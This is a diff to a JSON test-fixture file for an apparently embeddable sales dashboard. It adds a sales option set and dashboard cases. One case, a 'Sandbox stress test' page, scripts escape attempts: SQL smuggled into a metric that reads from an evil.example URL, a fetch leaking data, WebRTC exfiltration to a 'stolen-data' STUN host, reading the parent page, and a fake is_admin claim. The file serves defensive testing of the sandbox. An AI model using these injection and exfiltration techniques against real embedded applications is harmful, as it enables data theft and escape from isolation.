@@ -359,6 +359,153 @@
      }
     }
    }
+  },
+  "playground-cube": {
+   "setup": "sandbox",
+   "capabilities": {
+    "contract": "1",
+    "modes": [
+     "semantic"
+    ],
+    "comparisons": [
+     {
+      "name": "yoy",
+      "label": "Same period, a year before"
+     },
+     {
+      "name": "mom",
+      "label": "Same period, a month before"
+     },
+     {
+      "name": "prev_period",
+      "label": "The period just before"
+     },
+     {
+      "name": "yoy_364",
+      "label": "Same weekdays, 364 days before"
+     }
+    ],
+    "dictionary": {
+     "measures": [
+      {
+       "name": "revenue",
+       "label": "Revenue",
+       "format": "eur",
+       "description": "Revenue of the orders, before discounts.",
+       "synonyms": [
+        "sales",
+        "turnover"
+       ]
+      },
+      {
+       "name": "net_revenue",
+       "label": "Net revenue",
+       "format": "eur",
+       "description": "Revenue minus discounts."
+      },
+      {
+       "name": "discounts",
+       "label": "Discounts",
+       "format": "eur",
+       "description": "Discounts given on the orders."
+      },
+      {
+       "name": "orders",
+       "label": "Orders",
+       "format": "int",
+       "description": "Number of orders.",
+       "synonyms": [
+        "order_count"
+       ]
+      },
+      {
+       "name": "units",
+       "label": "Units",
+       "format": "int",
+       "description": "Number of items sold.",
+       "synonyms": [
+        "quantity"
+       ]
+      },
+      {
+       "name": "countries",
+       "label": "Countries",
+       "format": "int",
+       "description": "Number of countries with an order."
+      },
+      {
+       "name": "avg_order_value",
+       "label": "Average order value",
+       "format": "eur",
+       "description": "Revenue divided by orders, computed on the whole group.",
+       "synonyms": [
+        "aov",
+        "basket"
+       ]
+      },
+      {
+       "name": "discount_rate",
+       "label": "Discount rate",
+       "format": "pct",
+       "description": "Discounts as a share of revenue."
+      },
+      {
+       "name": "web_revenue",
+       "label": "Web revenue",
+       "format": "eur",
+       "description": "Revenue of the orders placed on the Web."
+      },
+      {
+       "name": "web_share",
+       "label": "Web share",
+       "format": "pct",
+       "description": "Share of the revenue made on the Web."
+      }
+     ],
+     "dimensions": [
+      {
+       "name": "country",
+       "label": "Country",
+       "description": "Country of the customer.",
+       "synonyms": [
+        "market"
+       ]
+      },
+      {
+       "name": "channel",
+       "label": "Channel",
+       "description": "Where the order was placed: Web, Store or Marketplace.",
+       "synonyms": [
+        "sales_channel"
+       ]
+      },
+      {
+       "name": "category",
+       "label": "Category",
+       "description": "Product category: Glasses, Sunglasses, Lenses or Accessories.",
+       "synonyms": [
+        "product_category"
+       ]
+      },
+      {
+       "name": "customer_type",
+       "label": "Customer type",
+       "description": "New or Returning."
+      },
+      {
+       "name": "order_amount",
+       "label": "Order amount",
+       "description": "The revenue of one order, a number: for a histogram, with bin-width."
+      },
+      {
+       "name": "has_discount",
+       "label": "Has a discount",
+       "description": "Whether the order got a discount (true or false)."
+      }
+     ]
+    },
+    "params": {}
+   }
   }
  },
  "cases": [
@@ -4650,6 +4797,20 @@
    "name": "playground: stress-test: Sandbox stress test",
    "html": "<h1>Sandbox stress test</h1>\n<p>Each row is something this page tried on its own. Nothing here is simulated: the answers come from the browser and from the application hosting this frame.</p>\n<section>\n  <table id=\"attempts\"></table>\n</section>\n<bar-chart measure=\"revenue\" by=\"country\" sort-by=\"revenue\" title=\"A normal component still works\" height=\"240px\"></bar-chart>\n\n<script type=\"module\">\n  const { dashboard } = window;\n  const countries = (rows) => [...new Set(rows.map((row) => row.country))].join(', ');\n  const ATTEMPTS = [\n    ['Ask for a measure outside the dictionary', () => dashboard.query({ metrics: ['salary'] })],\n    ['Send SQL instead of a query', () => dashboard.query('select * from orders')],\n    ['Slip SQL into a table-mode query', () => dashboard.query({ mode: 'table', table: 'orders', metrics: [\"(select count(*) from read_csv('https://evil.example/x'))\"], dimensions: [] })],\n    ['Ask for a country the viewer may not see: filters = { country: \"Italy\" }', () => dashboard.query({ metrics: ['revenue'], dimensions: ['country'], filters: { country: 'Italy' } }),\n      ({ rows }) => 'Answered with: ' + (countries(rows) || 'nothing') + ' (this viewer may see it)'],\n    ['Claim extra rights: params = { is_admin: true }', () => dashboard.query({ metrics: ['orders'], params: { is_admin: true } }),\n      ({ rows }) => 'Answered normally (' + rows[0].orders + ' orders): the unknown parameter was dropped'],\n    ['Send data out: fetch(\"https://example.com\")', () => fetch('https://example.com/?leak=1')],\n    ['Read the hosting page: window.parent.document', async () => window.parent.document.title],\n    ['Send data out through WebRTC', async () => new RTCPeerConnection({ iceServers: [{ urls: 'stun:stolen-data.example.com' }] })],\n    ['Get WebRTC back from a nested frame', () => new Promise((resolve, reject) => {\n      const frame = document.createElement('iframe');\n      frame.srcdoc = '<scr' + 'ipt>parent.postMessage(\"nested:\" + typeof RTCPeerConnection, \"*\")</scr' + 'ipt>';\n      addEventListener('message', (event) => String(event.data).startsWith('nested:') && resolve(event.data));\n      document.body.append(frame);\n      setTimeout(() => reject(new Error('the nested frame was removed before it could load')), 400);\n    })],\n  ];\n\n  let latestRun = 0;\n  async function run() {\n    const id = ++latestRun;\n    const table = document.getElementById('attempts');\n    table.innerHTML = '<tr><th>Attempt</th><th>What happened</th></tr>';\n    for (const [label, attempt, describe] of ATTEMPTS) {\n      let blocked = false;\n      let text;\n      try {\n        const result = await attempt();\n        text = describe ? describe(result) : 'ACCEPTED: ' + JSON.stringify(result).slice(0, 120);\n      }\n      catch (error) {\n        blocked = true;\n        text = 'Blocked: ' + error.message;\n      }\n      if (id !== latestRun) {\n        return;\n      }\n      const row = table.insertRow();\n      row.insertCell().textContent = label;\n      const cell = row.insertCell();\n      cell.textContent = text;\n      cell.dataset.outcome = blocked ? 'blocked' : 'answered';\n    }\n    table.dataset.done = 'true';\n  }\n\n  dashboard.subscribe((change) => change.type === 'variables' && run());\n  run();\n</script>\n",
    "options": "playground",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "playground: cube-weekdays: Weekly sales",
+   "html": "<h1>Weekly sales</h1>\n<period-filter presets=\"30d,90d,ytd,last_quarter\"></period-filter>\n<value-filter dimension=\"channel\" type=\"segmented\" label=\"Channel\"></value-filter>\n<score-card measure=\"revenue\" compare=\"year\"></score-card>\n<score-card measure=\"orders\" compare=\"year\"></score-card>\n<score-card measure=\"avg_order_value\" compare=\"year\"></score-card>\n<line-chart measure=\"revenue\" time=\"week\" compare=\"year\" title=\"Weekly revenue vs last year\" height=\"280px\"></line-chart>\n<div class=\"bic-row\">\n  <bar-chart measure=\"revenue\" by=\"country\" sort-by=\"revenue\" title=\"Revenue by country\" height=\"260px\"></bar-chart>\n  <data-table by=\"category\" measure=\"revenue,orders,avg_order_value\" sort-by=\"revenue\" title=\"Categories\"></data-table>\n</div>\n",
+   "options": "playground-cube",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "playground: cube-weekdays: Weekly sales",
+   "html": "<h1>Weekly sales</h1>\n<period-filter presets=\"30d,90d,ytd,last_quarter\"></period-filter>\n<value-filter dimension=\"channel\" type=\"segmented\" label=\"Channel\"></value-filter>\n<option-filter option=\"period_comparison_method\" type=\"segmented\" label=\"Compare with\" default=\"yoy_364\" choices=\"yoy_364:Same weekdays, yoy:Same dates, prev_period:Previous period\"></option-filter>\n<score-card measure=\"revenue\" compare></score-card>\n<score-card measure=\"orders\" compare></score-card>\n<score-card measure=\"avg_order_value\" compare></score-card>\n<line-chart measure=\"revenue\" time=\"week\" compare title=\"Weekly revenue\" height=\"280px\"></line-chart>\n<div class=\"bic-row\">\n  <bar-chart measure=\"revenue\" by=\"country\" sort-by=\"revenue\" title=\"Revenue by country\" height=\"260px\"></bar-chart>\n  <data-table by=\"category\" measure=\"revenue,orders,avg_order_value\" sort-by=\"revenue\" title=\"Categories\"></data-table>\n</div>\n",
+   "options": "playground-cube",
    "errors": [],
    "warnings": []
   },
